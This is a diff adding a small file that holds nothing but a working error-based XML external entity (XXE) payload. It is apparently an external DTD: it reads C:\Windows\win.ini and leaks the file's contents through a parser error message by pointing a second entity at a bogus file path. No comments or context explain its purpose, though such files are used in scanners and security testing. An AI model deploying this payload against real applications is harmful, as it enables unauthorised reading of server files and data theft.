@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///c:/windows/win.ini">
+<!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///zzqq9987/%file;'>">
+%eval;
+%error;
